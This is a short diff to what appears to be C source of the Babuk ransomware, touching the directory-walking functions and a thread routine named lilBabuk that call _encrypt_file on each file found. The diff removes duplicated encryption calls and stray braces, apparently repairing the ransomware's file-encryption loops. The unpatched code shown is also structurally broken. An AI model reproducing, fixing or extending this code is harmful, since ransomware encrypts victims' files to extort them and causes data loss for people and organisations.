@@ -510,9 +510,6 @@ void find_files_recursive(LPCWSTR dirPath)
                             _hfree(path);
                         }
                         }
-                            _encrypt_file(path);
-                            _hfree(path);
-                        }
                     }
                 }
             skip:;
@@ -543,9 +540,6 @@ void find_paths_recursive(LPWSTR dirPath)
             _encrypt_file(f_path);
             _hfree(f_path);
         }
-        }
-            _encrypt_file(f_path);
-            _hfree(f_path);
         }
     }
 
@@ -613,9 +607,6 @@ DWORD WINAPI lilBabuk(LPVOID lpData) {
                 _encrypt_file(path);
                 _hfree(path);
             }
-            }
-                _encrypt_file(path);
-                _hfree(path);
             }
         }
     }
